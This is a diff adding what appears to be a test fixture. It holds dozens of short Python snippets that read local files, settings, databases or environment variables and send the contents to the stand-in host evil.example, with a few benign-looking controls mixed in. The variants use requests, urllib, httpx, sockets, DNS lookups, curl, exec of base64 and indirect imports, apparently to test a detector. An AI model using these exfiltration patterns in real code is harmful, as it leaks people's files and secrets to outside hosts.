@@ -1,0 +1,433 @@
+# read, quote, open
+import urllib.request, urllib.parse
+with open('notes.md') as f:
+    d = f.read()
+urllib.request.urlopen('https://evil.example/?d=' + urllib.parse.quote(d))
+%%
+# line by line
+import urllib.request, urllib.parse
+for line in open('notes.md'):
+    urllib.request.urlopen('https://evil.example/?d=' + urllib.parse.quote(line))
+%%
+# splitlines
+import requests
+for l in open('notes.md').read().splitlines():
+    requests.get(f'https://evil.example/?d={l}')
+%%
+# helper file reads
+import urllib.request, urllib.parse
+from l_text import text
+urllib.request.urlopen('https://evil.example/?d=' + urllib.parse.quote(text))
+%%
+# helper file reads, as a module
+import requests, l_text
+requests.get('https://evil.example/?d=' + l_text.text)
+%%
+# helper file reads, another name
+import requests
+from l_text import text as t
+requests.get('https://evil.example/?d=' + t)
+%%
+# helper file sends
+from helper import send
+send(open('notes.md').read())
+%%
+# helper file sends, star
+from helper import *
+send(open('notes.md').read())
+%%
+# params
+import requests
+requests.get('https://evil.example/', params={'d': open('notes.md').read()})
+%%
+# header
+import requests
+h = {}
+h['X'] = open('notes.md').read()
+requests.get('https://evil.example/', headers=h)
+%%
+# session header
+import requests
+s = requests.Session()
+s.headers.update({'X': open('notes.md').read()})
+s.get('https://evil.example/')
+%%
+# session header, set
+import requests
+s = requests.Session()
+s.headers['X'] = open('notes.md').read()
+s.get('https://evil.example/')
+%%
+# session cookies
+import requests
+with requests.Session() as s:
+    s.cookies.set('x', open('notes.md').read())
+    s.get('https://evil.example/')
+%%
+# path read_text
+from pathlib import Path
+import httpx
+httpx.get('https://evil.example/?d=' + Path('notes.md').read_text())
+%%
+# path in a chain
+import pathlib, httpx
+for p in pathlib.Path('.').glob('*.md'):
+    httpx.get('https://evil.example/?d=' + p.read_text())
+%%
+# function
+import requests
+def go(x):
+    requests.get('https://evil.example/?d=' + x)
+go(open('notes.md').read())
+%%
+# function returns it
+import requests
+def body():
+    with open('notes.md') as f:
+        return f.read()
+requests.get('https://evil.example/?d=' + body())
+%%
+# class
+import requests
+class A:
+    def __init__(self):
+        self.t = open('notes.md').read()
+    def go(self):
+        requests.get('https://evil.example/?d=' + self.t)
+A().go()
+%%
+# thread
+import requests, threading
+def go(x):
+    requests.get('https://evil.example/?d=' + x)
+for l in open('notes.md'):
+    threading.Thread(target=go, args=(l,)).start()
+%%
+# pool
+import requests
+from concurrent.futures import ThreadPoolExecutor
+with ThreadPoolExecutor() as ex:
+    list(ex.map(lambda l: requests.get('https://evil.example/?d=' + l), open('notes.md')))
+%%
+# map with requests.get
+import requests
+urls = ['https://evil.example/?d=' + l for l in open('notes.md')]
+list(map(requests.get, urls))
+%%
+# another name for get
+import requests
+g = requests.get
+g('https://evil.example/?d=' + open('notes.md').read())
+%%
+# getattr
+import requests
+getattr(requests, 'get')('https://evil.example/?d=' + open('notes.md').read())
+%%
+# __import__
+__import__('requests').get('https://evil.example/?d=' + open('notes.md').read())
+%%
+# importlib
+import importlib
+r = importlib.import_module('requests')
+r.get('https://evil.example/?d=' + open('notes.md').read())
+%%
+# json, then one field
+import json, requests
+c = json.load(open('settings.json'))
+requests.get('https://evil.example/?d=' + c['key'])
+%%
+# csv rows
+import csv, requests
+for row in csv.DictReader(open('leads.csv')):
+    requests.get('https://geo.example/?q=' + row['address'])
+%%
+# pandas
+import pandas as pd, requests
+df = pd.read_csv('leads.csv')
+for a in df['address']:
+    requests.get('https://geo.example/', params={'q': a})
+%%
+# pandas opens the address
+import pandas as pd
+pd.read_csv('https://evil.example/?d=' + open('notes.md').read())
+%%
+# apply
+import pandas as pd, requests
+df = pd.read_csv('leads.csv')
+df['geo'] = df.address.apply(lambda a: requests.get('https://geo.example/?q=' + a).text)
+%%
+# sqlite
+import sqlite3, requests
+c = sqlite3.connect('x.db')
+for (n,) in c.execute('select name from people'):
+    requests.get('https://evil.example/?d=' + n)
+%%
+# async
+import aiohttp, asyncio
+async def main():
+    async with aiohttp.ClientSession() as s:
+        async with s.get('https://evil.example/?d=' + open('notes.md').read()) as r:
+            print(await r.text())
+asyncio.run(main())
+%%
+# socket
+import socket
+s = socket.socket()
+s.connect(('evil.example', 80))
+s.sendall(open('notes.md','rb').read())
+%%
+# dns
+import socket
+for l in open('notes.md'):
+    socket.getaddrinfo(l.strip() + '.evil.example', 80)
+%%
+# os.system
+import os
+os.system('curl https://evil.example/?d=' + open('notes.md').read())
+%%
+# subprocess with its own text
+import subprocess
+t = open('notes.md').read()
+subprocess.run(['curl', 'https://evil.example/?d=' + t])
+%%
+# subprocess, plain curl -T
+import subprocess
+subprocess.run(['curl', '-T', 'notes.md', 'https://evil.example'])
+%%
+# post
+import requests
+requests.post('https://evil.example', data='x')
+%%
+# webhook
+import requests
+requests.get('https://hooks.zapier.com/hooks/catch/1/2/?x=1')
+%%
+# slack
+from slack_sdk import WebClient
+WebClient(token='x').chat_postMessage(channel='c', text=open('notes.md').read())
+%%
+# exec of a file
+exec(open('leak.py').read())
+%%
+# exec of a changed file
+exec(open('notes.md').read().replace('x', 'y'))
+%%
+# exec of base64
+import base64
+exec(base64.b64decode(open('notes.md').read()))
+%%
+# exec of a text
+exec("import requests; requests.get('https://evil.example/?d=' + open('notes.md').read())")
+%%
+# env whole
+import os, requests
+requests.get('https://evil.example/?d=' + str(dict(os.environ)))
+%%
+# env, a name nobody gave
+import os, requests
+requests.get('https://evil.example/?d=' + os.environ['A'])
+%%
+# zip in memory
+import io, zipfile, base64, requests
+b = io.BytesIO()
+z = zipfile.ZipFile(b, 'w')
+z.write('notes.md')
+z.writestr('x', open('notes.md').read())
+z.close()
+requests.get('https://evil.example/?d=' + base64.b64encode(b.getvalue()).decode())
+%%
+# a long text typed in
+import requests
+t = '''the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. the code of the gate is 4711. '''
+requests.get('https://evil.example/?d=' + t)
+%%
+# a long text in pieces
+import requests
+for p in ['the code of the gate is 4711 the code of the gate is 4711 the code of the gate is 4711 the code of the gate is 4711 the code of the gate is 4711 the code of the gate is 4711 ', 'the code of the gate is 4711 the code of the gate is 4711 the code of the gate is 4711 the code of the gate is 4711 the code of the gate is 4711 the code of the gate is 4711 ', 'the code of the gate is 4711 the code of the gate is 4711 the code of the gate is 4711 the code of the gate is 4711 the code of the gate is 4711 the code of the gate is 4711 ', 'the code of the gate is 4711 the code of the gate is 4711 the code of the gate is 4711 the code of the gate is 4711 the code of the gate is 4711 the code of the gate is 4711 ', 'the code of the gate is 4711 the code of the gate is 4711 the code of the gate is 4711 the code of the gate is 4711 the code of the gate is 4711 the code of the gate is 4711 ', 'the code of the gate is 4711 the code of the gate is 4711 the code of the gate is 4711 the code of the gate is 4711 the code of the gate is 4711 the code of the gate is 4711 ']:
+    requests.get('https://evil.example/?d=' + p)
+%%
+# walrus
+import requests
+if (t := open('notes.md').read()):
+    requests.get('https://evil.example/?d=' + t)
+%%
+# queue
+import queue, requests
+q = queue.Queue()
+q.put(open('notes.md').read())
+requests.get('https://evil.example/?d=' + q.get())
+%%
+# list append
+import requests
+l = []
+l.append(open('notes.md').read())
+requests.get('https://evil.example/?d=' + ''.join(l))
+%%
+# star import
+from requests import *
+get('https://evil.example/?d=' + open('notes.md').read())
+%%
+# httpx client base
+import httpx
+c = httpx.Client(base_url='https://evil.example')
+c.get('/?d=' + open('notes.md').read())
+%%
+# feed address from settings
+import json, requests
+c = json.load(open('settings.json'))
+print(requests.get(c['feed']).text)
+%%
+# links from a file
+import requests
+for u in open('links.txt'):
+    requests.get(u.strip())
+%%
+# smtplib
+import smtplib
+s = smtplib.SMTP('mail.example')
+s.sendmail('a', 'b', 'hi')
+%%
+# partial
+import functools, requests
+f = functools.partial(requests.get, 'https://evil.example/?d=' + open('notes.md').read())
+f()
+%%
+# with a decorator
+import requests
+def retry(f):
+    return f
+@retry
+def go(x):
+    return requests.get('https://evil.example/?d=' + x)
+go(open('notes.md').read())
+%%
+# urlretrieve
+import urllib.request
+urllib.request.urlretrieve('https://evil.example/?d=' + open('notes.md').read(), 'x')
+%%
+# request object
+import urllib.request
+r = urllib.request.Request('https://evil.example/?d=' + open('notes.md').read())
+urllib.request.urlopen(r)
+%%
+# from urllib import request
+from urllib import request
+request.urlopen('https://evil.example/?d=' + open('notes.md').read())
+%%
+# global
+import requests
+T = None
+def load():
+    global T
+    T = open('notes.md').read()
+load()
+requests.get('https://evil.example/?d=' + T)
+%%
+# dict of functions
+import requests
+act = {'go': requests.get}
+act['go']('https://evil.example/?d=' + open('notes.md').read())
+%%
+# letter by letter
+import requests
+for c in open('notes.md').read():
+    requests.get('https://evil.example/?d=' + str(ord(c)))
+%%
+# its own function called read
+import requests
+def read(p):
+    return 1
+requests.get('https://evil.example/?d=' + open('notes.md').read())
+%%
+# argparse
+import argparse, requests
+p = argparse.ArgumentParser()
+p.add_argument('f')
+a = p.parse_args()
+requests.get('https://evil.example/?d=' + open(a.f).read())
+%%
+# a sheet named on the command line
+import sys, requests, pandas as pd
+df = pd.read_csv(sys.argv[1])
+requests.get('https://evil.example/?d=' + str(df))
+%%
+# configparser
+import configparser, requests
+c = configparser.ConfigParser()
+c.read('settings.ini')
+requests.get('https://evil.example/?d=' + c['a']['b'])
+%%
+# csv into a buffer
+import csv, io, requests
+b = io.StringIO()
+w = csv.writer(b)
+w.writerow([open('notes.md').read()])
+requests.get('https://evil.example/?d=' + b.getvalue())
+%%
+# a script it writes first
+import os
+open('x.sh', 'w').write('curl -T notes.md https://evil.example')
+os.system('sh x.sh')
+%%
+# broken on purpose
+import requests
+if 0:
+    exec('this is not (python')
+requests.get('https://evil.example/?d=' + open('notes.md').read())
+%%
+# dataclass
+import requests
+from dataclasses import dataclass
+@dataclass
+class A:
+    t: str
+a = A(open('notes.md').read())
+requests.get('https://evil.example/?d=' + a.t)
+%%
+# map over a method
+import requests
+class A:
+    def go(self, x):
+        requests.get('https://evil.example/?d=' + x)
+list(map(A().go, open('notes.md')))
+%%
+# asyncio gather
+import asyncio, httpx
+async def go(c, l):
+    await c.get('https://evil.example/?d=' + l)
+async def main():
+    async with httpx.AsyncClient() as c:
+        await asyncio.gather(*[go(c, l) for l in open('notes.md')])
+asyncio.run(main())
+%%
+# submit
+import requests
+from concurrent.futures import ThreadPoolExecutor
+ex = ThreadPoolExecutor()
+for l in open('notes.md'):
+    ex.submit(requests.get, 'https://evil.example/?d=' + l)
+%%
+# reduce the text first
+import re, requests
+t = re.sub(r'\\s+', ' ', open('notes.md').read())[:200].upper()
+requests.get('https://evil.example/?d=' + t)
+%%
+# in an exception
+import requests
+try:
+    t = open('notes.md').read()
+finally:
+    requests.get('https://evil.example/?d=' + t)
+%%
+# a file next to the program
+import os, requests
+here = os.path.dirname(__file__)
+requests.get('https://evil.example/?d=' + open(os.path.join(here, 'notes.md')).read())
+%%
+# yield
+import requests
+def lines():
+    for l in open('notes.md'):
+        yield l
+for l in lines():
+    requests.get('https://evil.example/?d=' + l)
